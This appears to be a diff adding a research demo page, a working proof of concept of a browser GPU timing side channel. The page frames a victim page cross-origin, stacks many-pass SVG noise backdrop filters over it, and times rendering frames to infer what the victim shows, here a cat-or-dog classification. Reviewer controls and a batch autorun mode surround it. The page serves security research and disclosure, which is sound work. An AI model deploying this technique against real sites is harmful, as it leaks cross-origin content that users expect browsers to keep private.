@@ -1,0 +1,459 @@
+<!DOCTYPE html>
+<!-- Hand-authored REVIEWER demo (intro popup, frame dropdown, Go button, result
+     banner). This is NOT produced by build_e2e_catsdogs.py -- that builder writes
+     to the sibling CatsDogs_Chrome151_E2E_Replica_Generated/ and never touches
+     this folder. cnn.html here is a frozen copy of the generated CNN page. -->
+<html lang="en">
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta charset="UTF-8">
+    <title>IFrame CNN Inference -- sparse backdrop probe</title>
+    <style>
+        html, body { background-color: #000000; padding: 0; margin: 0; color: white; font-family: monospace; overflow: hidden; }
+
+        /* The iframe and measurement probe are siblings. The probe paints on
+           top and samples the iframe's cached surface as its backdrop, without
+           applying a filter directly to the iframe or its ancestor. */
+        .stage {
+            width: max(100vw, calc(2000px / var(--dpr, 1)));
+            height: max(100vh, calc(2000px / var(--dpr, 1)));
+            position: absolute;
+            top: 0;
+            left: 0;
+            overflow: hidden;
+            isolation: isolate;
+        }
+        #cnn-frame {
+            position: absolute;
+            inset: 0;
+            width: max(100vw, calc(2000px / var(--dpr, 1)));
+            height: max(100vh, calc(2000px / var(--dpr, 1)));
+            border: none;
+            display: block;
+        }
+        .backdrop-probe {
+            position: absolute;
+            inset: 0;
+            width: max(100vw, calc(2000px / var(--dpr, 1)));
+            height: max(100vh, calc(2000px / var(--dpr, 1)));
+            pointer-events: none;
+        }
+        .lens-zip1 {
+            -webkit-backdrop-filter: url(#gpu-zip-1);
+            backdrop-filter: url(#gpu-zip-1);
+        }
+        .lens-zip2 {
+            -webkit-backdrop-filter: url(#gpu-zip-2);
+            backdrop-filter: url(#gpu-zip-2);
+        }
+
+        /* ---- Reviewer UI (overlays the 2000px attack stage) ---- */
+        #controls {
+            position: fixed; top: 12px; right: 12px; z-index: 20;
+            background: rgba(20,20,20,0.92); border: 1px solid #444; border-radius: 6px;
+            padding: 12px 14px; font-family: monospace; font-size: 13px; color: #ddd;
+            display: flex; flex-direction: column; gap: 8px; min-width: 340px;
+        }
+        #controls .row { display: flex; gap: 8px; align-items: center; }
+        #controls label { color: #9c9; }
+        #frameSel { flex: 1; background: #222; color: #ddd; border: 1px solid #555; padding: 4px; }
+        #goBtn {
+            padding: 6px 18px; font: inherit; font-weight: bold; color: #fff;
+            background: #2e7d32; border: 1px solid #1b5e20; border-radius: 4px; cursor: pointer;
+        }
+        #goBtn:disabled { background: #555; border-color: #444; color: #999; cursor: not-allowed; }
+        #status { color: #888; font-size: 12px; min-height: 1em; }
+
+        #result-banner {
+            position: fixed; top: 0; left: 0; right: 0; z-index: 30; display: none;
+            padding: 14px 18px; font-family: monospace; font-size: 16px; font-weight: bold;
+            color: #fff; text-align: center;
+        }
+        #result-banner.ok  { background: #2e7d32; }
+        #result-banner.bad { background: #c62828; }
+
+        #intro-modal {
+            position: fixed; inset: 0; z-index: 40;
+            background: rgba(0,0,0,0.82); display: flex; align-items: center; justify-content: center;
+        }
+        #intro-modal .box {
+            background: #1a1a1a; border: 1px solid #444; border-radius: 8px;
+            padding: 26px 30px; max-width: 520px; color: #ddd;
+            font-family: monospace; font-size: 14px; line-height: 1.5; text-align: center;
+        }
+        #intro-modal .box button {
+            margin-top: 20px; padding: 8px 30px; font: inherit; font-weight: bold;
+            color: #fff; background: #1565c0; border: 1px solid #0d47a1; border-radius: 4px; cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+    <div id="result-banner"></div>
+
+    <div id="controls">
+        <div class="row">
+            <label for="frameSel">Frame</label>
+            <select id="frameSel"></select>
+        </div>
+        <div class="row">
+            <button id="goBtn" disabled>Go</button>
+            <span id="status">loading…</span>
+        </div>
+        <div id="envinfo" style="font-size:11px;color:#8a8;white-space:pre-wrap;word-break:break-all;border-top:1px solid #333;padding-top:6px;margin-top:2px;"></div>
+    </div>
+
+    <div id="intro-modal">
+        <div class="box">
+            <!-- REVIEWER TEXT: configure later -->
+            <p id="intro-text">Placeholder: this is a live demonstration of the cross-origin
+            function-stealing side channel. Pick a frame, wait for it to load, then press Go.</p>
+            <button id="introOk">OK</button>
+        </div>
+    </div>
+
+    <div id="svg-defs-container"></div>
+    <div id="stage" class="stage">
+        <iframe id="cnn-frame" scrolling="no"></iframe>
+        <!-- Starts with NO lens class: transparent, so the raw translated victim
+             is visible until Go. lens-zip1 is added only when measurement begins. -->
+        <div id="backdrop-probe" class="backdrop-probe"></div>
+    </div>
+<script>
+    const dpr = window.devicePixelRatio || 1;
+    document.documentElement.style.setProperty('--dpr', dpr);
+
+    // ============================================================
+    // OUTER amplifier page. Mirrors the MULTI-FRAME PROTOCOL params of the
+    // original single-file experiment; forwards them to the inner cnn.html so
+    // one Selenium-launched load = one fully-configured run.
+    //   ?frameNumber=0-9      -- which of the 10 INTERACTIVE_IFRAMES to load
+    //   ?repeat=N             -- bookkeeping only, baked into the CSV filename
+    // ============================================================
+    const urlParams = new URLSearchParams(location.search);
+    const frameNumber = Math.max(0, Math.min(9, parseInt(urlParams.get('frameNumber'), 10) || 0));
+    const repeat = parseInt(urlParams.get('repeat'), 10) || 0;
+    // ?autorun=1 is for the batch collector only: skip the intro, load the frame
+    // and press Go automatically once the victim has painted.
+    const autorun = urlParams.get('autorun') === '1';
+
+    // Same 10 Wikimedia Commons cat/dog images as the original experiment; only
+    // `label` is used here (the inner cnn.html owns the actual iframe/CNN).
+    const INTERACTIVE_IFRAMES = [
+        { src: "https://commons.wikimedia.org/wiki/File:Cat03.jpg", w: 600, h: 599, label: "cat" },
+        { src: "https://commons.wikimedia.org/wiki/File:K%C4%B1z%C4%B1l%27s_dog_Beyaz%E2%80%93IMG_5539_01.jpg", w: 800, h: 533, label: "dog" },
+        { src: "https://commons.wikimedia.org/wiki/File:Heterochromia_dog,_Struga.jpg", w: 400, h: 600, label: "dog" },
+        { src: "https://commons.wikimedia.org/wiki/File:Colossus_the_Cat_2.JPG", w: 800, h: 567, label: "cat" },
+        { src: "https://commons.wikimedia.org/wiki/File:Cat_November_2010-1a.jpg", w: 449, h: 600, label: "cat" },
+        { src: "https://commons.wikimedia.org/wiki/File:Felis_silvestris_catus_lying_on_rice_straw.jpg", w: 800, h: 533, label: "cat" },
+        { src: "https://commons.wikimedia.org/wiki/File:Dog_at_N%C3%B8rre_Vorup%C3%B8r_Strand.jpg", w: 703, h: 600, label: "dog" },
+        { src: "https://commons.wikimedia.org/wiki/File:Dog,_Baku_(P1090239).jpg", w: 800, h: 600, label: "dog" },
+        { src: "https://commons.wikimedia.org/wiki/File:British_shorthair_with_calico_coat_(2).jpg", w: 449, h: 599, label: "cat" },
+        { src: "https://commons.wikimedia.org/wiki/File:Canis_lupus_familiaris,_Neuss_(DE)_--_2024_--_0008.jpg", w: 400, h: 600, label: "dog" }
+    ];
+    // Dropdown-driven: frameNumber (from URL) is only the initial selection.
+    let currentFrameNumber = frameNumber;
+
+    // Reviewer path defaults to the local static frame router on :8787. The
+    // victim is served cross-origin from that separate origin -- serving
+    // _WIKIPEDIA_REPLICA over any static server exposes  /?frameNumber=N , and
+    // its index.html redirects to the matching snapshot. iframes need no CORS.
+    const replicaBase = (urlParams.get('replicaBase') || 'https://drop-b6c59b07-f5c.valuable-stegosaurus.workers.dev/index.html').replace(/\/$/, '');
+    function victimSrcFor(n) { return `${replicaBase}?frameNumber=${n}`; }
+
+    // The two filters are deliberately identical, including their fixed seed.
+    // Switching filter references invalidates the backdrop probe without also
+    // changing the noise pattern between measurements.
+    (function injectGpuZipDefs() {
+        const NOISE_PASSES = 133; // + the initial SourceGraphic blend = 30 total
+        const extra = Array(NOISE_PASSES).fill('<feBlend in2="noise" mode="multiply" />').join('\n                ');
+        const oneFilter = (id) => `
+        <filter id="${id}">
+                <feTurbulence type="turbulence" baseFrequency="0.9 0.9" numOctaves="1" seed="1" stitchTiles="stitch" result="noise"/>
+                <feBlend in="SourceGraphic" in2="noise" mode="multiply" />
+                ${extra}
+        </filter>`;
+        document.getElementById('svg-defs-container').innerHTML =
+            `<svg width="0" height="0" xmlns="http://www.w3.org/2000/svg"><defs>${oneFilter('gpu-zip-1')}${oneFilter('gpu-zip-2')}</defs></svg>`;
+    })();
+
+    const cnnFrame = document.getElementById('cnn-frame');
+    const backdropProbe = document.getElementById('backdrop-probe');
+
+    // Ask the inner CNN document to force this block's classifier color, and
+    // resolve only once it acknowledges the recomputed frame has presented, so
+    // the outer measurement loop starts timing on a settled CNN output.
+    function setColorRemote(state) {
+        return new Promise((resolve) => {
+            const onMsg = (e) => {
+                if (e.data && e.data.type === 'settled') {
+                    window.removeEventListener('message', onMsg);
+                    resolve();
+                }
+            };
+            window.addEventListener('message', onMsg);
+            cnnFrame.contentWindow.postMessage({ type: 'setColor', state }, '*');
+        });
+    }
+
+    async function measureGpuFilterLoop(blocks = 20, sampleDurationMs = 10000, session = 1, frameLabel = 'unknown') {
+        let allResults = [];
+
+        const STABLE_FRAMES = 7;
+        const nextFrame = () => new Promise(resolve => requestAnimationFrame(resolve));
+
+        async function measureSparseBackdropPulses(block, state, durationMs) {
+            const frames = [];
+            const endTime = performance.now() + durationMs;
+            let frameIndex = 0;
+            let pulseId = 0;
+            let currentZip = backdropProbe.classList.contains('lens-zip2') ? 2 : 1;
+
+            while (performance.now() < endTime) {
+                // The continuation runs before this frame paints. Switching the
+                // filter reference here makes the next RAF include that paint.
+                const mutationFrameTime = await nextFrame();
+                const previousClass = `lens-zip${currentZip}`;
+                currentZip = currentZip === 1 ? 2 : 1;
+                backdropProbe.classList.replace(previousClass, `lens-zip${currentZip}`);
+                pulseId++;
+
+                let previousTime = mutationFrameTime;
+                for (let frameAfterPulse = 1; frameAfterPulse <= STABLE_FRAMES; frameAfterPulse++) {
+                    const now = await nextFrame();
+                    frames.push({
+                        session,
+                        color: frameLabel,
+                        block,
+                        action: state,
+                        zipVariant: currentZip,
+                        seed: 1,
+                        pulseId,
+                        framesSinceInvalidation: frameAfterPulse,
+                        frameIndex: ++frameIndex,
+                        duration: now - previousTime,
+                        timestamp: now,
+                    });
+                    previousTime = now;
+                }
+
+            }
+
+            return frames;
+        }
+        // Switch the classifier color once per block and settle it before any
+        // timed pulse. Each pulse swaps identical fixed-seed backdrop filters,
+        // then observes seven RAFs before starting the next pulse immediately.
+        for (let b = 1; b <= blocks; b++) {
+            // block 1 always sends the "native" command (XO terminal matrix "-1000 1000"); this
+            // physically renders black on cat frames and white on dog frames (XO) -- a fixed
+            // per-species polarity of the compiled network, not something branched on here.
+            // See predict_species_from_pulses.py for how species is recovered from block order.
+            const state = (b === 1) ? 'native' : 'flipped';
+            console.log(`--- Block ${b} -- forced state ${state} ---`);
+            await setColorRemote(state);
+
+            // let the color switch settle before timing anything -- unmeasured
+            await new Promise(resolve => setTimeout(resolve, b === 1 ? 0 : 10000));
+
+            console.log(`--- Block ${b} -- sparse backdrop pulses for ${sampleDurationMs}ms ---`);
+            const frames = await measureSparseBackdropPulses(b, state, sampleDurationMs);
+            allResults.push(...frames);
+        }
+
+        return allResults;
+    }
+
+    async function runDifferentialExperiment(frameNumberArg, repeatArg) {
+        const BLOCKS = 2; // block 1 = frame's own ground truth, block 2 = opposite
+        const SAMPLE_DURATION_MS = 20000; // backdrop-pulse window per block
+        const frame = INTERACTIVE_IFRAMES[frameNumberArg];
+
+        console.log(`Starting Sparse Backdrop Probe E2E: Frame ${frameNumberArg} (${frame.label})`);
+
+        const results = await measureGpuFilterLoop(BLOCKS, SAMPLE_DURATION_MS, 1, frame.label);
+
+        downloadCSV(results, frameNumberArg, repeatArg);
+        const summary = publishRunSummary(results, frameNumberArg, repeatArg, frame);
+        finishRun(summary);
+    }
+
+    // Compute the decision in-page so the orchestration process does not need a
+    // second CSV-analysis pass. The block order is fixed by the protocol:
+    // native is block 1 and flipped is block 2. A larger native median means
+    // dog; a larger flipped median means cat (same rule as the historical
+    // predict_species_from_pulses.py decoder).
+    // Only the peak frame of each pulse (the heavy GPU-ZIP recompute) carries the
+    // signal; other frames sit at the ~16.7ms vsync floor. Drop anything at/below
+    // the threshold before medianing, else both blocks collapse to vsync.
+    const MIN_THRESHOLD = 200;
+    function median(values) {
+        const xs = values.filter(Number.isFinite).filter(v => v > MIN_THRESHOLD).sort((a, b) => a - b);
+        if (!xs.length) return null;
+        const mid = Math.floor(xs.length / 2);
+        return xs.length % 2 ? xs[mid] : (xs[mid - 1] + xs[mid]) / 2;
+    }
+
+    function publishRunSummary(results, frameNumberArg, repeatArg, frame) {
+        const byAction = { native: [], flipped: [] };
+        results.forEach(row => {
+            if (byAction[row.action]) byAction[row.action].push(Number(row.duration));
+        });
+        const nativeMedianMs = median(byAction.native);
+        const flippedMedianMs = median(byAction.flipped);
+        const contrastMs = (nativeMedianMs == null || flippedMedianMs == null)
+            ? null : nativeMedianMs - flippedMedianMs;
+        const predicted = contrastMs == null ? 'unknown' : (contrastMs > 0 ? 'dog' : 'cat');
+        const expected = frame.label;
+        const summary = {
+            type: 'e2e151-result', version: 1,
+            frameNumber: frameNumberArg, repeat: repeatArg,
+            expected, predicted, success: predicted === expected,
+            nativeMedianMs, flippedMedianMs, contrastMs,
+            nativeSamples: byAction.native.length,
+            flippedSamples: byAction.flipped.length,
+            totalSamples: results.length,
+            timestamp: new Date().toISOString()
+        };
+        window.__e2eResult = summary;
+        window.parent.postMessage(summary, '*');
+        console.log('E2E151_RESULT ' + JSON.stringify(summary));
+        return summary;
+    }
+
+    function downloadCSV(data, frameNumberArg, repeatArg) {
+        // Seed and FramesSinceInvalidation identify the noise pattern and each
+        // sample's position relative to the most recent seed mutation.
+        let csvContent = "Session,Color,Block,Action,ZipVariant,Seed,PulseId,FramesSinceInvalidation,FrameIndex,Duration_ms,Timestamp_ms\n";
+
+        data.forEach(row => {
+            csvContent += `${row.session},${row.color},${row.block},${row.action},${row.zipVariant},${row.seed},${row.pulseId},${row.framesSinceInvalidation},${row.frameIndex},${row.duration.toFixed(4)},${row.timestamp.toFixed(4)}\n`;
+        });
+
+        const blob = new Blob([csvContent], { type: 'text/csv;charset=utf-8;' });
+        const link = document.createElement("a");
+        const url = URL.createObjectURL(blob);
+
+        // Filename prefix kept identical to the original single-file experiment
+        // so the Selenium automation's glob-match keeps working unchanged.
+        const frameTag = (frameNumberArg === undefined) ? '' : `_frame${frameNumberArg}`;
+        const repTag = (repeatArg === undefined) ? '' : `_rep${repeatArg}`;
+        const filename = `gpu_filter_backdrop_sparse_benchmark${frameTag}${repTag}_${Date.now()}.csv`;
+
+        link.setAttribute("href", url);
+        link.setAttribute("download", filename);
+        link.style.visibility = 'hidden';
+        document.body.appendChild(link);
+        link.click();
+        document.body.removeChild(link);
+    }
+
+    // ============================================================
+    // Reviewer-facing interactive shell: dropdown + Go + result banner.
+    // Nothing auto-starts. The attack runs only when Go is pressed.
+    // ============================================================
+    const controlsEl = document.getElementById('controls');
+    const frameSel = document.getElementById('frameSel');
+    const goBtn = document.getElementById('goBtn');
+    const statusEl = document.getElementById('status');
+    const banner = document.getElementById('result-banner');
+    let running = false;
+
+    function setStatus(msg) { statusEl.textContent = msg; }
+
+    // Environment info surfaced via JS (WebGL renderer / userAgent / DPR).
+    (function showEnv() {
+        let renderer = 'n/a';
+        try {
+            const gl = document.createElement('canvas').getContext('webgl')
+                    || document.createElement('canvas').getContext('experimental-webgl');
+            const dbg = gl && gl.getExtension('WEBGL_debug_renderer_info');
+            if (dbg) renderer = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
+        } catch (e) {}
+        document.getElementById('envinfo').textContent =
+            'DPR ' + (window.devicePixelRatio || 1) + '  ·  GPU ' + renderer + '\n' + navigator.userAgent;
+    })();
+
+    // Populate the dropdown from the same table cnn.html uses.
+    INTERACTIVE_IFRAMES.forEach((f, i) => {
+        const opt = document.createElement('option');
+        opt.value = i;
+        opt.textContent = `${i}: ${f.label}`;
+        frameSel.appendChild(opt);
+    });
+    frameSel.value = String(currentFrameNumber);
+
+    function cnnWin() { return cnnFrame.contentWindow; }
+
+    // (Re)load the victim for the selected frame. cnn.html now shows ONLY the raw
+    // translated victim on load (no filters) and posts {frameReady}; it does not
+    // activate the attack chain until we post {start}.
+    function loadFrame(n) {
+        currentFrameNumber = n;
+        running = false;
+        goBtn.disabled = true;
+        banner.style.display = 'none';
+        backdropProbe.classList.remove('lens-zip1', 'lens-zip2'); // raw: no probe filter
+        setStatus(`loading frame ${n} (${INTERACTIVE_IFRAMES[n].label})…`);
+        document.title = `Frame ${n} — loading`;
+        cnnFrame.src = `cnn.html?frameNumber=${n}&repeat=${repeat}&src=${encodeURIComponent(victimSrcFor(n))}`;
+    }
+
+    window.addEventListener('message', (e) => {
+        if (!e.data) return;
+        // Raw victim is up and painted -> let the reviewer press Go.
+        if (e.data.type === 'frameReady' && !running) {
+            goBtn.disabled = false;
+            setStatus(`frame ${currentFrameNumber} ready — press Go`);
+            if (autorun) goBtn.click();
+        }
+        // cnn.html finished activating the attack chain -> begin measurement.
+        else if (e.data.type === 'ready' && running) {
+            backdropProbe.classList.add('lens-zip1'); // arm the GPU-ZIP probe
+            setStatus('running attack…');
+            runDifferentialExperiment(currentFrameNumber, repeat);
+        }
+    });
+
+    frameSel.addEventListener('change', () => loadFrame(parseInt(frameSel.value, 10) || 0));
+
+    goBtn.addEventListener('click', () => {
+        if (goBtn.disabled || running) return;
+        running = true;
+        goBtn.disabled = true;
+        setStatus('starting attack…');
+        document.title = `Frame ${currentFrameNumber} — running`;
+        controlsEl.style.display = 'none'; // hide panels so they don't distort the flooded tile
+        cnnWin().postMessage({ type: 'start' }, '*'); // measurement begins on {ready}
+    });
+
+    // End of a run: write the decision to the tab title + on-screen banner and
+    // remove ALL filters (probe + cnn chain) so the raw page is shown again.
+    function fmt(v) { return v == null ? 'n/a' : Number(v).toFixed(2); }
+    function finishRun(summary) {
+        running = false;
+        backdropProbe.classList.remove('lens-zip1', 'lens-zip2');
+        cnnWin().postMessage({ type: 'reset' }, '*'); // cnn.html clears #lyr/#amp -> raw
+        controlsEl.style.display = ''; // bring controls back so another frame can be run
+
+        const ok = summary.success;
+        const title = `Frame ${summary.frameNumber}: ${summary.predicted.toUpperCase()} `
+            + `(expected ${summary.expected.toUpperCase()}) ${ok ? '✓' : '✗'}`;
+        document.title = title;
+        banner.textContent = title
+            + `  ·  contrast ${fmt(summary.contrastMs)}ms `
+            + `(native ${fmt(summary.nativeMedianMs)} / flipped ${fmt(summary.flippedMedianMs)})`;
+        banner.className = ok ? 'ok' : 'bad';
+        banner.style.display = 'block';
+        setStatus('done — pick another frame to run again');
+        goBtn.disabled = false;
+    }
+
+    // Intro popup first; the default frame loads only after the reviewer clicks OK.
+    document.getElementById('introOk').addEventListener('click', () => {
+        document.getElementById('intro-modal').style.display = 'none';
+        loadFrame(currentFrameNumber);
+    });
+    if (autorun) document.getElementById('introOk').click();
+</script>
+</body>
+</html>
